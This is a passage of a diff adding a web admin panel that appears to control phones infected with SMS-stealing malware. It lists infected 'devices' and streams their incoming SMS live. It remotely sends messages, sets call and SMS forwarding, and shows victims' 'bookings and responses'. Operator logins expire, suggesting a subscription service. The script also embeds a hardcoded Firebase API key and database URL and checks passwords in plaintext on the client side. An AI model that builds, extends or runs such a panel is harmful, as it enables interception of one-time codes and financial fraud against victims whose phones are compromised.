@@ -1,0 +1,982 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>👑 Mr Rock Star — Admin Panel</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@600;800;900&family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #f7b500;
+    --bg-grad: linear-gradient(180deg, #ffca28 0%, #f7b500 100%);
+    --card: #ffffff;
+    --border: #111111;
+    --text: #111111;
+    --muted: #4b5563;
+    --green: #16a34a;
+    --red: #dc2626;
+    --blue: #0e7490;
+    --purple: #6d28d9;
+    --pink: #be185d;
+    --orange: #c2410c;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Poppins', sans-serif; }
+  body {
+    background: var(--bg-grad);
+    color: var(--text);
+    min-height: 100vh;
+    padding-bottom: 50px;
+    overflow-x: hidden;
+  }
+
+  /* ===== LOGIN ===== */
+  #login-screen {
+    position: fixed; inset: 0; z-index: 100;
+    background: linear-gradient(180deg, #ffca28 0%, #f7b500 100%);
+    display: flex; align-items: center; justify-content: center; padding: 20px;
+  }
+  .login-card {
+    width: 100%; max-width: 390px;
+    background: #fff;
+    border: 2px solid #111;
+    border-radius: 24px; padding: 32px 24px;
+    box-shadow: 0 12px 40px rgba(0,0,0,0.3);
+  }
+  .login-logo { text-align: center; font-size: 42px; margin-bottom: 6px; animation: float 3s ease-in-out infinite; }
+  @keyframes float { 0%,100%{transform:translateY(0)} 50%{transform:translateY(-6px)} }
+  .login-title { text-align: center; font-size: 26px; font-family: 'Orbitron', sans-serif; font-weight: 900; letter-spacing: 2px; color: #111; margin-bottom: 4px; }
+  .login-sub { text-align: center; font-size: 12px; color: #374151; margin-bottom: 24px; letter-spacing: 0.6px; }
+  .login-input-wrap { margin-bottom: 15px; }
+  .login-label { font-size: 11px; color: #111; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 6px; display: block; font-weight: 700; }
+  .login-input { width: 100%; background: #fff; border: 1.5px solid #111; color: #111; padding: 14px 15px; border-radius: 12px; font-size: 14px; outline: none; }
+  .login-input:focus { border-color: #b45309; box-shadow: 0 0 0 3px rgba(180,83,9,0.2); }
+  .login-btn { width: 100%; margin-top: 10px; padding: 15px; border: none; border-radius: 12px; cursor: pointer; background: #111; color: #ffd54a; font-size: 15px; font-weight: 800; letter-spacing: 1px; box-shadow: 0 8px 25px rgba(0,0,0,0.3); transition: 0.3s; }
+  .login-btn:hover { background: #1f2937; transform: translateY(-2px); }
+  .login-error { margin-top: 12px; text-align: center; color: #b91c1c; font-size: 12px; display: none; }
+  .login-footer { margin-top: 20px; text-align: center; font-size: 10px; color: #4b5563; letter-spacing: 1px; }
+
+  /* ===== APP ===== */
+  #app-screen.hidden { display: none !important; }
+  .brand-header {
+    display: flex; flex-direction: column; align-items: center; padding: 16px 12px 8px; gap: 6px;
+    position: sticky; top: 0; z-index: 25;
+    background: #f7b500;
+    border-bottom: 2px solid rgba(0,0,0,0.15);
+  }
+  .brand-headline { font-size: 21px; font-family: 'Orbitron', sans-serif; font-weight: 900; letter-spacing: 2px; color: #111; text-align: center; }
+  .expiry-timer-box { font-size: 11px; font-weight: 700; color: #052e16; background: rgba(34,197,94,0.22); border: 1px solid rgba(22,163,74,0.6); padding: 4px 16px; border-radius: 20px; font-variant-numeric: tabular-nums; }
+  .expiry-timer-box.warning { color: #78350f; background: rgba(250,204,21,0.3); border-color: rgba(180,83,9,0.6); }
+  .expiry-timer-box.danger { color: #7f1d1d; background: rgba(239,68,68,0.25); border-color: rgba(220,38,38,0.65); }
+
+  .top-bar { display: flex; gap: 8px; padding: 6px 12px 8px; }
+  .pill-btn { flex: 1; background: rgba(255,255,255,0.92); border: 1.5px solid #111; color: #111; padding: 9px; border-radius: 10px; font-size: 12px; font-weight: 700; display: flex; align-items: center; justify-content: center; gap: 5px; cursor: pointer; transition: 0.2s; }
+  .pill-btn:hover { box-shadow: 0 4px 12px rgba(0,0,0,0.15); }
+  .pill-btn .dot-green { width: 8px; height: 8px; border-radius: 50%; background: #22c55e; }
+  .pill-btn .star { color: #b45309; }
+  .pill-btn.logout { color: #b91c1c; border-color: #b91c1c; }
+  .pill-btn.refresh-btn { color: #0e7490; border-color: #0e7490; }
+
+  /* SUMMARY */
+  .summary-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; padding: 0 12px 10px; }
+  .summary-card { background: #fff; border: 2px solid #111; border-radius: 12px; padding: 10px 8px; text-align: center; box-shadow: 0 4px 14px rgba(0,0,0,0.15); }
+  .summary-card .sum-num { font-size: 20px; font-weight: 800; font-family: 'Orbitron', sans-serif; line-height: 1.1; }
+  .summary-card .sum-label { font-size: 10px; color: #374151; margin-top: 3px; letter-spacing: 0.5px; text-transform: uppercase; font-weight: 700; }
+  .summary-card.total .sum-num { color: #111; }
+  .summary-card.online .sum-num { color: #16a34a; }
+  .summary-card.offline .sum-num { color: #dc2626; }
+
+  .search-wrap { padding: 0 12px 10px; }
+  .search-box { width: 100%; background: #fff; border: 1.5px solid #111; color: #111; padding: 11px 14px; border-radius: 10px; font-size: 13px; outline: none; }
+  .search-box:focus { box-shadow: 0 0 0 3px rgba(0,0,0,0.12); }
+  .status-filter-bar { display: flex; gap: 8px; padding: 0 12px 12px; }
+  .status-pill-btn { flex: 1; background: rgba(255,255,255,0.9); border: 1.5px solid #111; color: #374151; padding: 8px; border-radius: 10px; font-size: 12px; font-weight: 700; cursor: pointer; text-align: center; }
+  .status-pill-btn.active-on { background: rgba(34,197,94,0.25); border-color: #16a34a; color: #052e16; }
+  .status-pill-btn.active-off { background: rgba(239,68,68,0.22); border-color: #dc2626; color: #7f1d1d; }
+  .status-pill-btn.active-all { background: #111; border-color: #111; color: #ffd54a; }
+
+  .tabs { display: flex; border-bottom: 2px solid rgba(0,0,0,0.15); padding: 0 12px; gap: 20px; }
+  .tab { padding: 10px 4px; font-size: 13px; color: #374151; cursor: pointer; border-bottom: 3px solid transparent; font-weight: 700; }
+  .tab.active { color: #111; border-bottom-color: #111; }
+
+  .content { padding: 14px 12px; }
+  .hidden { display: none !important; }
+
+  .dev-card { background: #fff; border: 2px solid #111; border-radius: 14px; padding: 14px; margin-bottom: 12px; cursor: pointer; box-shadow: 0 6px 20px rgba(0,0,0,0.12); transition: 0.25s; }
+  .dev-card:hover { transform: translateY(-2px); box-shadow: 0 10px 26px rgba(0,0,0,0.18); }
+  .dev-top { display: flex; justify-content: space-between; align-items: flex-start; }
+  .dev-left { display: flex; gap: 10px; align-items: center; }
+  .dev-icon { width: 42px; height: 42px; border-radius: 10px; background: rgba(0,0,0,0.07); border: 1px solid rgba(0,0,0,0.15); display: flex; align-items: center; justify-content: center; font-size: 18px; }
+  .dev-id-badge { background: #111; color: #ffd54a; font-size: 10px; font-weight: 700; padding: 2px 6px; border-radius: 5px; margin-right: 4px; }
+  .dev-model { font-size: 15px; font-weight: 700; color: #111; }
+  .dev-date { font-size: 11px; color: #4b5563; margin-top: 2px; }
+  .status-pill { display: inline-flex; align-items: center; gap: 5px; padding: 4px 10px; border-radius: 20px; font-size: 11px; font-weight: 700; }
+  .status-off { background: rgba(217,119,6,0.18); color: #7c2d12; border: 1px solid rgba(217,119,6,0.45); }
+  .status-on { background: rgba(34,197,94,0.2); color: #052e16; border: 1px solid rgba(22,163,74,0.45); }
+
+  .sim-row { margin-top: 10px; font-size: 12px; color: #1f2937; display: flex; gap: 8px; flex-wrap: wrap; }
+  .sim-row span b { color: #4b5563; font-weight: 600; }
+  .dev-bottom { display: flex; justify-content: space-between; align-items: center; margin-top: 12px; padding-top: 10px; border-top: 1px solid rgba(0,0,0,0.1); font-size: 11px; color: #4b5563; }
+  .dev-live-msg { margin-top: 10px; padding: 10px; border-radius: 10px; background: #fff; border: 2px solid #111; }
+  .dev-live-msg .live-head { display: flex; justify-content: space-between; align-items: center; font-size: 10px; color: #16a34a; margin-bottom: 4px; font-weight: 700; }
+  .dev-live-msg .live-body { font-size: 12px; color: #16a34a; line-height: 1.45; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; font-weight: 600; }
+
+  .detail-header { background: #fff; border: 2px solid #111; border-radius: 14px; padding: 12px; display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; }
+  .detail-header .icon-box { width: 36px; height: 36px; border-radius: 9px; background: rgba(0,0,0,0.07); border: 1px solid rgba(0,0,0,0.15); display: flex; align-items: center; justify-content: center; margin-right: 10px; }
+  .detail-title { font-size: 15px; font-weight: 800; color: #111; }
+  .detail-sub { font-size: 11px; color: #374151; }
+  .del-btn { background: rgba(220,38,38,0.12); border: 1.5px solid #b91c1c; color: #b91c1c; padding: 6px 10px; border-radius: 7px; font-size: 12px; cursor: pointer; font-weight: 700; }
+
+  .action-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 12px; }
+  .act-tile { border: 1.5px solid #111; border-radius: 12px; padding: 13px 8px; font-size: 13px; font-weight: 700; color: #111; cursor: pointer; background: #fff; display: flex; align-items: center; justify-content: center; gap: 6px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
+  .act-tile:hover { transform: translateY(-2px); }
+  .act-call { background: rgba(79,70,229,0.12); }
+  .act-sms { background: rgba(13,148,136,0.12); }
+  .act-user { background: rgba(234,88,12,0.12); }
+  .act-fwd { background: rgba(219,39,119,0.12); }
+  .act-mac { grid-column: span 2; background: rgba(124,58,237,0.12); }
+
+  .cf-banner, .fwd-banner { background: rgba(34,197,94,0.2); border: 1.5px solid #16a34a; color: #052e16; border-radius: 12px; padding: 10px 14px; font-size: 12px; margin-bottom: 10px; display: flex; justify-content: space-between; align-items: center; font-weight: 600; }
+  .sim-info-bar { display: flex; justify-content: space-around; background: #fff; border: 1.5px solid #111; border-radius: 12px; padding: 11px; font-size: 12px; margin-bottom: 14px; font-weight: 600; }
+  .sim-info-bar .s1 { color: #0e7490; }
+  .sim-info-bar .s2 { color: #166534; }
+
+  .logs-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; }
+  .logs-title { font-size: 14px; font-weight: 800; display: flex; align-items: center; gap: 8px; color: #111; }
+  .log-search { background: #fff; border: 1.5px solid #111; color: #111; font-size: 12px; padding: 5px 8px; border-radius: 8px; outline: none; }
+
+  /* Screenshot jaisa message card */
+  .log-card, .msg-card {
+    background: #fff;
+    border: 2px solid #111;
+    border-radius: 14px; padding: 14px; margin-bottom: 12px;
+    box-shadow: 0 4px 14px rgba(0,0,0,0.1);
+    position: relative;
+  }
+  .log-top, .msg-sender-row { display: flex; justify-content: space-between; align-items: center; margin-bottom: 8px; }
+  .log-sender { background: #f3f4f6; border: 1px solid #111; padding: 3px 9px; border-radius: 7px; font-size: 11px; font-weight: 700; color: #111; }
+  .log-dev { color: #374151; font-size: 11px; background: #f3f4f6; padding: 3px 9px; border-radius: 7px; }
+  .log-msg, .msg-body { font-size: 14px; line-height: 1.5; color: #16a34a; font-weight: 600; margin-bottom: 10px; word-break: break-word; }
+  .log-foot { display: flex; justify-content: space-between; align-items: center; font-size: 12px; color: #374151; font-weight: 600; gap: 6px; flex-wrap: wrap; }
+  .sim-tag { background: #f3f4f6; color: #111; padding: 3px 9px; border-radius: 7px; border: 1px solid #111; font-weight: 700; }
+  .copy-btn { background: #fff; border: 1.5px solid #111; color: #111; padding: 4px 10px; border-radius: 7px; cursor: pointer; font-size: 11px; font-weight: 700; }
+  .msg-num-badge { background: #111; color: #ffd54a; font-size: 10px; font-weight: 700; padding: 2px 7px; border-radius: 10px; display: inline-block; margin-bottom: 6px; }
+  .resp-card { background: #fff; border: 2px solid #111; border-radius: 14px; padding: 14px; margin-bottom: 12px; }
+  .device-filter-bar { display: flex; gap: 6px; overflow-x: auto; padding-bottom: 10px; margin-bottom: 8px; }
+  .dev-filter-pill { background: #fff; border: 1.5px solid #111; color: #374151; padding: 6px 12px; border-radius: 20px; font-size: 11px; white-space: nowrap; cursor: pointer; font-weight: 600; }
+  .dev-filter-pill.active { background: #111; border-color: #111; color: #ffd54a; }
+
+  .modal-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.55); backdrop-filter: blur(4px); display: flex; align-items: center; justify-content: center; z-index: 50; padding: 16px; }
+  .modal { background: #fff; border: 2px solid #111; border-radius: 18px; width: 100%; max-width: 400px; padding: 20px; box-shadow: 0 0 45px rgba(0,0,0,0.35); }
+  .modal-head { display: flex; justify-content: space-between; align-items: center; margin-bottom: 14px; }
+  .modal-title { font-size: 16px; font-weight: 800; display: flex; align-items: center; gap: 8px; color: #111; }
+  .close-x { background: none; border: none; color: #374151; font-size: 22px; cursor: pointer; }
+  .field-label { font-size: 11px; color: #374151; text-transform: uppercase; margin-bottom: 6px; letter-spacing: 0.8px; font-weight: 700; }
+  .input-box { width: 100%; background: #fff; border: 1.5px solid #111; color: #111; padding: 12px; border-radius: 10px; font-size: 13px; margin-bottom: 12px; outline: none; }
+  textarea.input-box { min-height: 90px; resize: vertical; }
+  .sim-pick { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 14px; }
+  .sim-pick button { background: #fff; border: 1.5px solid #111; color: #111; padding: 12px; border-radius: 10px; font-size: 13px; font-weight: 700; cursor: pointer; }
+  .sim-pick button.active { background: #111; color: #ffd54a; }
+  .modal-submit { width: 100%; background: #111; color: #ffd54a; border: none; padding: 14px; border-radius: 10px; font-size: 14px; font-weight: 700; cursor: pointer; }
+  .modal-submit.cyan { background: #0e7490; color: #fff; }
+  .modal-submit.red { background: #b91c1c; color: #fff; margin-top: 10px; }
+  .modal-submit.dark { background: #374151; color: #fff; margin-top: 10px; }
+  .mac-status-box { background: #fff; border: 1.5px solid #111; border-radius: 10px; padding: 12px; margin-bottom: 12px; display: flex; justify-content: space-between; align-items: center; }
+  .mac-status-box .dot { width: 10px; height: 10px; border-radius: 50%; background: #64748b; display: inline-block; margin-right: 8px; }
+  .mac-status-box.running { border-color: #16a34a; background: rgba(34,197,94,0.15); color: #052e16; }
+  .mac-status-box.running .dot { background: #22c55e; }
+</style>
+</head>
+<body>
+
+<!-- LOGIN -->
+<div id="login-screen">
+  <div class="login-card">
+    <div class="login-logo">👑</div>
+    <div class="login-title">MR ROCK STAR</div>
+    <div class="login-sub">✨ Secure Admin Control Panel ✨</div>
+    <div class="login-input-wrap">
+      <label class="login-label">Username</label>
+      <input id="login-user" class="login-input" placeholder="Enter username" autocomplete="off" />
+    </div>
+    <div class="login-input-wrap">
+      <label class="login-label">Password</label>
+      <input id="login-pass" class="login-input" type="password" placeholder="Enter password" />
+    </div>
+    <button class="login-btn" onclick="doLogin()">🔓 LOGIN</button>
+    <div id="login-error" class="login-error"></div>
+    <div class="login-footer">FIREBASE PROTECTED ACCESS · V2.0</div>
+  </div>
+</div>
+
+<!-- APP -->
+<div id="app-screen" class="hidden">
+  <div class="brand-header">
+    <div class="brand-headline">👑 MR ROCK STAR 👑</div>
+    <div id="expiry-timer-box" class="expiry-timer-box">⏳ Loading expiry...</div>
+  </div>
+
+  <div class="top-bar">
+    <div class="pill-btn"><span class="dot-green" id="conn-dot"></span> <span id="online-count">0</span></div>
+    <div class="pill-btn" id="star-monitor-btn" onclick="toggleStarMonitor()">
+      <span class="star">★</span> <span id="fav-count">0</span>
+    </div>
+    <div class="pill-btn refresh-btn" onclick="refreshAll()">↻ Refresh</div>
+    <div class="pill-btn logout" onclick="doLogout()">⏻ Logout</div>
+  </div>
+
+  <!-- SUMMARY -->
+  <div class="summary-grid">
+    <div class="summary-card total"><div class="sum-num" id="sum-total">0</div><div class="sum-label">Total Devices</div></div>
+    <div class="summary-card online"><div class="sum-num" id="sum-online">0</div><div class="sum-label">Online</div></div>
+    <div class="summary-card offline"><div class="sum-num" id="sum-offline">0</div><div class="sum-label">Offline</div></div>
+  </div>
+
+  <div class="search-wrap">
+    <input id="search-box" class="search-box" placeholder="🔍 Search in devices..." oninput="renderDevices()" />
+  </div>
+
+  <div class="status-filter-bar">
+    <div class="status-pill-btn active-all" id="btn-filter-all" onclick="setStatusFilter('all')">ALL</div>
+    <div class="status-pill-btn" id="btn-filter-online" onclick="setStatusFilter('online')">🟢 ONLINE</div>
+    <div class="status-pill-btn" id="btn-filter-offline" onclick="setStatusFilter('offline')">🔴 OFFLINE</div>
+  </div>
+
+  <div class="tabs">
+    <div class="tab active" onclick="switchTab('devices', this)">Devices</div>
+    <div class="tab" onclick="switchTab('messages', this)">Messages</div>
+    <div class="tab" onclick="switchTab('response', this)">Response</div>
+    <div class="tab" onclick="switchTab('settings', this)">Settings</div>
+  </div>
+
+  <div id="tab-devices" class="content">
+    <div id="devices-container"><div style="color:#111; text-align:center; padding:30px;">⏳ Connecting to Firebase...</div></div>
+  </div>
+
+  <div id="device-detail" class="content hidden">
+    <div class="detail-header">
+      <div style="display:flex; align-items:center;">
+        <div class="icon-box">🤖</div>
+        <div>
+          <div class="detail-title" id="det-model">-</div>
+          <div class="detail-sub" id="det-id">-</div>
+        </div>
+      </div>
+      <div style="display:flex; align-items:center; gap:8px;">
+        <button class="del-btn" id="det-star-btn" style="color:#b45309; border-color:#b45309;" onclick="toggleDeviceStar()">★</button>
+        <button class="del-btn" onclick="deleteDevice()">🗑</button>
+        <span class="status-pill status-off" id="det-status">● OFF</span>
+        <button class="del-btn" style="color:#374151; border-color:#9ca3af;" onclick="backToList()">↻</button>
+      </div>
+    </div>
+
+    <div id="det-cf-banner" class="cf-banner hidden">
+      <span id="det-cf-text">📞 Call Forward Active</span>
+      <button class="copy-btn" onclick="deactivateCallForward()">OFF</button>
+    </div>
+    <div id="det-fwd-banner" class="fwd-banner hidden">
+      <span id="det-fwd-text">→ SMS Forward Active</span>
+      <button class="copy-btn" onclick="deactivateSmsForward()">OFF</button>
+    </div>
+
+    <div class="action-grid">
+      <button class="act-tile act-call" onclick="openCallModal()">📞 Call Forwarding</button>
+      <button class="act-tile act-sms" onclick="openModal('modal-sms')">✈ Send Sms</button>
+      <button class="act-tile act-user" onclick="openUserDetails()">👤 User Details</button>
+      <button class="act-tile act-fwd" onclick="openSmsForwardModal()">→ Sms Forwarder</button>
+      <button class="act-tile act-mac" onclick="openMacModal()">💻 Macbook Auto</button>
+    </div>
+
+    <div class="sim-info-bar">
+      <span class="s1">📱 <span id="det-sim1">-</span></span>
+      <span class="s2">📱 <span id="det-sim2">-</span></span>
+    </div>
+
+    <div class="logs-header">
+      <div class="logs-title">☰ Live Logs (Inbox)</div>
+      <input class="log-search" placeholder="🔍 Search logs..." oninput="renderDetailLogs()" id="detail-log-search" />
+    </div>
+
+    <div id="detail-logs"></div>
+  </div>
+
+  <div id="tab-messages" class="content hidden">
+    <div class="device-filter-bar" id="device-filter-bar">
+      <div class="dev-filter-pill active" onclick="setMsgDeviceFilter('all', this)">All Devices</div>
+    </div>
+    <div id="messages-container"></div>
+  </div>
+
+  <div id="tab-response" class="content hidden"><div id="response-container"></div></div>
+
+  <div id="tab-settings" class="content hidden">
+    <div class="resp-card">
+      <div class="modal-title" style="margin-bottom:10px;">⚙ Settings</div>
+      <p style="font-size:12px; color:#374151;">Firebase live stream active · Real incoming SMS.</p>
+    </div>
+  </div>
+</div>
+
+<!-- MODALS -->
+<div id="modal-sms" class="modal-overlay hidden">
+  <div class="modal">
+    <div class="modal-head"><div class="modal-title">💬 Send SMS</div><button class="close-x" onclick="closeModal('modal-sms')">✕</button></div>
+    <input class="input-box" id="sms-target" placeholder="Target ..." />
+    <textarea class="input-box" id="sms-body" placeholder="Enter message.."></textarea>
+    <div class="field-label">SELECT SIM CARD</div>
+    <div class="sim-pick">
+      <button class="active" onclick="pickSim(this, 0)">📱 SIM 1</button>
+      <button onclick="pickSim(this, 1)">📱 SIM 2</button>
+    </div>
+    <button class="modal-submit" onclick="submitSMS()">Send Now</button>
+  </div>
+</div>
+
+<div id="modal-call" class="modal-overlay hidden">
+  <div class="modal">
+    <div class="modal-head"><div class="modal-title">📞 CALL FORWARDING</div><button class="close-x" onclick="closeModal('modal-call')">✕</button></div>
+    <div class="field-label">SELECT SIM CARD</div>
+    <div class="sim-pick">
+      <button class="active" onclick="pickSim(this, 0)">📱 SIM 1</button>
+      <button onclick="pickSim(this, 1)">📱 SIM 2</button>
+    </div>
+    <input class="input-box" id="call-redirect" placeholder="Enter Redirect Number..." />
+    <button class="modal-submit cyan" onclick="submitCallForward(true)">ACTIVATE</button>
+    <button class="modal-submit red" onclick="submitCallForward(false)">DEACTIVATE</button>
+  </div>
+</div>
+
+<div id="modal-number" class="modal-overlay hidden">
+  <div class="modal">
+    <div class="modal-head"><div class="modal-title">📝 Number Change</div><button class="close-x" onclick="closeModal('modal-number')">✕</button></div>
+    <div class="field-label">PHONE NUMBER</div>
+    <input class="input-box" id="fwd-phone" placeholder="Enter phone number" />
+    <div class="field-label">SELECT SIM CARD</div>
+    <div class="sim-pick">
+      <button class="active" onclick="pickSim(this, 0)">📱 SIM 1</button>
+      <button onclick="pickSim(this, 1)">📱 SIM 2</button>
+    </div>
+    <button class="modal-submit" onclick="submitNumberUpdate()">✔ UPDATE</button>
+  </div>
+</div>
+
+<div id="modal-mac" class="modal-overlay hidden">
+  <div class="modal">
+    <div class="modal-head"><div class="modal-title">💻 Macbook Setup</div><button class="close-x" onclick="closeModal('modal-mac')">✕</button></div>
+    <div class="field-label">TARGET SIM CARD</div>
+    <div class="sim-pick">
+      <button id="mac-sim1-btn" class="active" onclick="pickMacSim(0)">📱 SIM 1</button>
+      <button id="mac-sim2-btn" onclick="pickMacSim(1)">📱 SIM 2</button>
+    </div>
+    <div class="field-label">MACBOOK STATUS</div>
+    <div id="mac-status-indicator" class="mac-status-box">
+      <span><span class="dot"></span> <span id="mac-status-text">STOPPED</span></span>
+      <span id="mac-status-sim" style="font-size:11px; color:#374151;">SIM 1</span>
+    </div>
+    <button class="modal-submit" onclick="submitMacAction(true)">⏻ START</button>
+    <button class="modal-submit red" onclick="submitMacAction(false)">⏹ STOP</button>
+    <button class="modal-submit dark" onclick="closeModal('modal-mac')">Close Panel</button>
+  </div>
+</div>
+
+<div id="modal-stream" class="modal-overlay hidden">
+  <div class="modal" style="max-width:460px;">
+    <div class="modal-head"><div class="modal-title">👤 User Bookings & Responses</div><button class="close-x" onclick="closeModal('modal-stream')">✕</button></div>
+    <div id="stream-content" style="max-height:68vh; overflow-y:auto;"></div>
+    <button class="modal-submit dark" style="margin-top:14px;" onclick="closeModal('modal-stream')">Close</button>
+  </div>
+</div>
+
+<script>
+const FIREBASE_CONFIG = {
+  apiKey: "AIzaSyC_vfy_0qta54dvNlfh1CUPEj79ofotFCo",
+  authDomain: "hospital-68-default-rtdb.firebaseio.com",
+  databaseURL: "https://hospital-68-default-rtdb.firebaseio.com",
+  projectId: "hospital-68",
+  storageBucket: "hospital-68.firebasestorage.app",
+  messagingSenderId: "63129268730",
+  appId: "1:343286597454:android:7ced5f217d02ae7a87401f"
+};
+const FIREBASE_URL = FIREBASE_CONFIG.databaseURL;
+const FIREBASE_KEY = FIREBASE_CONFIG.apiKey;
+
+let devices = [], selectedDeviceId = null, currentSim = 0, macSelectedSim = 0;
+let statusFilter = "all", msgDeviceFilter = "all", allMessages = [];
+let macTimerInterval = null, esClients = null, esMessages = null;
+let isMonitoringActive = false, monitoredDeviceId = null, userDetailsInterval = null;
+let expiryInterval = null, userExpiryTs = 0;
+
+function esc(s) { return String(s ?? "").replace(/[&<>"']/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c])); }
+function fmtAgo(ts) { if (!ts) return "-"; const diff = Math.floor((Date.now() - Number(ts)) / 1000); if (diff < 60) return diff + "s ago"; if (diff < 3600) return Math.floor(diff/60) + "m ago"; if (diff < 86400) return Math.floor(diff/3600) + "h ago"; return Math.floor(diff/86400) + " days ago"; }
+function parseAnyTime(t) { if (!t) return 0; if (typeof t === "number") return t; const s = String(t).trim(); if (/^\d+$/.test(s)) return Number(s); const m = s.match(/(\d{1,2})-(\d{1,2})-(\d{4})[^0-9]*(\d{1,2}):(\d{2})(?::(\d{2}))?\s*(am|pm)?/i); if (m) { let [, dd, mm, yyyy, hh, min, sec, ap] = m; let h = Number(hh); if (ap) { ap = ap.toLowerCase(); if (ap === "pm" && h < 12) h += 12; if (ap === "am" && h === 12) h = 0; } return new Date(Number(yyyy), Number(mm)-1, Number(dd), h, Number(min), Number(sec||0)).getTime(); } const parsed = Date.parse(s); return isNaN(parsed) ? 0 : parsed; }
+function fmtTime(ts) { if (!ts) return "-"; const n = Number(ts); const d = new Date(isNaN(n) ? ts : n); if (isNaN(d)) return String(ts); return d.toLocaleString("en-IN", { day:"2-digit", month:"short", hour:"2-digit", minute:"2-digit" }); }
+function fmtDate(ts) { if (!ts) return "-"; const d = new Date(Number(ts)); return isNaN(d) ? "-" : d.toISOString().slice(0, 10); }
+function isSameDevice(a, b) { if (!a || !b) return false; return String(a).trim().toLowerCase() === String(b).trim().toLowerCase(); }
+
+/* EXPIRY */
+function startExpiryTimer(expiryDateStr) {
+  if (expiryInterval) { clearInterval(expiryInterval); expiryInterval = null; }
+  if (!expiryDateStr) { document.getElementById("expiry-timer-box").textContent = "⏳ No Expiry Limit"; return; }
+  userExpiryTs = new Date(expiryDateStr + "T23:59:59").getTime();
+  updateExpiryDisplay();
+  expiryInterval = setInterval(updateExpiryDisplay, 1000);
+}
+function updateExpiryDisplay() {
+  const box = document.getElementById("expiry-timer-box");
+  let diff = userExpiryTs - Date.now();
+  if (diff <= 0) {
+    box.textContent = "⛔ ACCOUNT EXPIRED"; box.className = "expiry-timer-box danger";
+    clearInterval(expiryInterval); expiryInterval = null;
+    setTimeout(() => { alert("⛔ Account expired!"); doLogout(); }, 1500);
+    return;
+  }
+  const d = Math.floor(diff/86400000), h = Math.floor((diff%86400000)/3600000), m = Math.floor((diff%3600000)/60000), s = Math.floor((diff%60000)/1000);
+  const p = n => String(n).padStart(2, "0");
+  box.textContent = `⏳ Expiry: ${d}d ${p(h)}h ${p(m)}m ${p(s)}s`;
+  box.className = "expiry-timer-box" + (d < 1 ? " danger" : d < 7 ? " warning" : "");
+}
+
+/* LOGIN */
+async function doLogin() {
+  const u = document.getElementById("login-user").value.trim();
+  const p = document.getElementById("login-pass").value.trim();
+  const errEl = document.getElementById("login-error");
+  errEl.style.display = "none";
+  if (!u || !p) { errEl.textContent = "⚠️ Username & Password required"; errEl.style.display = "block"; return; }
+  try {
+    const res = await fetch(`${FIREBASE_URL}/users.json?auth=${FIREBASE_KEY}`);
+    const users = await res.json();
+    let matched = null;
+    if (users) Object.values(users).forEach(o => { if (o && o.username === u && String(o.password) === p) matched = o; });
+    if (!matched) { errEl.textContent = "❌ Wrong Username or Password"; errEl.style.display = "block"; return; }
+    if (matched.accountExpiry) {
+      const exp = new Date(matched.accountExpiry + "T23:59:59");
+      if (Date.now() > exp.getTime()) { errEl.textContent = "⛔ Account Expired"; errEl.style.display = "block"; return; }
+    }
+    sessionStorage.setItem("mrrockstar_logged", "1");
+    sessionStorage.setItem("mrrockstar_user", matched.username);
+    sessionStorage.setItem("mrrockstar_expiry", matched.accountExpiry || "");
+    document.getElementById("login-screen").style.display = "none";
+    document.getElementById("app-screen").classList.remove("hidden");
+    startExpiryTimer(matched.accountExpiry);
+    initApp();
+  } catch (e) { errEl.textContent = "❌ Network Error: " + e.message; errEl.style.display = "block"; }
+}
+function doLogout() { if (expiryInterval) clearInterval(expiryInterval); sessionStorage.clear(); location.reload(); }
+function checkAutoLogin() {
+  if (sessionStorage.getItem("mrrockstar_logged") === "1") {
+    document.getElementById("login-screen").style.display = "none";
+    document.getElementById("app-screen").classList.remove("hidden");
+    startExpiryTimer(sessionStorage.getItem("mrrockstar_expiry") || "");
+    initApp();
+  }
+}
+
+/* APP */
+function initApp() {
+  refreshAll();
+  startLiveClientsStream();
+  startLiveMessagesStream();
+  setInterval(fetchDevices, 1000);
+}
+
+function parseMessagesData(data) {
+  const msgs = [];
+  if (!data || typeof data !== "object") return msgs;
+  Object.entries(data).forEach(([devKey, node]) => {
+    if (!node || typeof node !== "object") return;
+    Object.entries(node).forEach(([msgKey, val]) => {
+      if (!val || typeof val !== "object") return;
+      const body = val.message ?? val.msg ?? val.body ?? val.text ?? "";
+      const sender = val.sender ?? val.from ?? val.number ?? val.address ?? "UNKNOWN";
+      const ts = parseAnyTime(val.dateTime ?? val.date ?? val.time ?? val.timestamp ?? 0);
+      if (!body && !sender) return;
+      msgs.push({ key: devKey + ":" + msgKey, deviceId: String(devKey).trim(), sender: String(sender).trim(), body: String(body).trim(), sim: val.sim ?? val.slot ?? 0, type: val.type || "incoming", time: ts });
+    });
+  });
+  const map = new Map(); msgs.forEach(m => map.set(m.key, m));
+  return Array.from(map.values()).sort((a,b) => b.time - a.time);
+}
+
+function buildDevices(data) {
+  if (!data) return [];
+  return Object.entries(data).filter(([,d]) => d && typeof d === "object").map(([id,d], idx) => ({
+    id, num: idx+1, model: d.modelName || "Unknown", provider: d.service_provider || "-",
+    status: d.status === true, sims: Array.isArray(d.sims) ? d.sims : [],
+    mobNo: d.mobNo || "", battery: d.battery ?? "-",
+    lastSeen: d.lastSeen || d.timestamp || parseAnyTime(d.joined) || Date.now(),
+    callForward: d.webhookEvent?.callForwardsmsForward || null,
+    smsForward: d.webhookEvent?.smsForward || d.webhookEvent?.smsForwarder || null,
+    macbookAuto: d.webhookEvent?.macbookAuto || null, raw: d
+  }));
+}
+
+async function fetchDevices() {
+  try {
+    const res = await fetch(`${FIREBASE_URL}/clients.json?auth=${FIREBASE_KEY}`);
+    if (!res.ok) throw new Error("HTTP " + res.status);
+    const data = await res.json();
